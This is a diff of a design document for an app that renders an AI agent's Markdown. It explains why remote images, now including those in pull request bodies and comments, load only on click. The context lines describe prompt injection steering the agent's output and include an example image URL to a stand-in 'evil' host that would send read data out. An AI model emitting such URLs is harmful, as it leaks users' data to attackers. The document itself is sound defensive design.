@@ -310,8 +310,11 @@ A document the agent reads can steer what it writes, and a remote image's
 URL can carry what it read to anyone (`![](https://evil/?d=<data>)`). So
 rendered Markdown never fetches remote `http(s)://` or `//` images, video, or
 audio on its own: each shows a placeholder with its alt text and host, and
-**Load** fetches only that item. Workspace files, attachments, and GitHub
-media proxied through the server in pull request views load as before.
+**Load** fetches only that item. Workspace files and attachments load as
+before. Images and videos in pull request bodies and comments are gated too,
+even though the server fetches them (with the user's GitHub credential);
+changed image files in a PR's code tab still load, since they come from the
+PR's own repository at its commit.
 
 There is deliberately no page-wide CSP for this: the web app reaches
 user-configured environments over arbitrary http(s) origins.
